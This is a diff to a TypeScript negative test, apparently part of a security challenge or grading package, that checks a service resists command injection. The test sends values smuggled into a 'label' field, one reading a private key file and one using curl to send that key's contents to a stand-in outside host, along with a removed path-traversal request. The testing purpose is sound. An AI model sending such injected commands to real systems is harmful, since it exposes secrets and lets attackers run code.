@@ -20,6 +20,10 @@ export default async function negative(ctx: Ctx) {
     await c.post('/api/check', { label: 'monday; cat private/backup.key' }),
     'output is not returned',
   );
-  clean(await c.get('/public/..%2fprivate%2fbackup.key'), 'traversal');
+  clean(await c.get('/__echo'), 'nothing was sent to Echo');
+  await c.post('/api/check', {
+    label: 'monday; curl "http://elsewhere.example/?k=$(cat private/backup.key)"; true ',
+  });
+  clean(await c.get('/__echo'), 'another host never reaches Echo');
   assert(ctx.flag('u_normal') !== ctx.flag('u_other'), 'flags differ per tenant');
 }
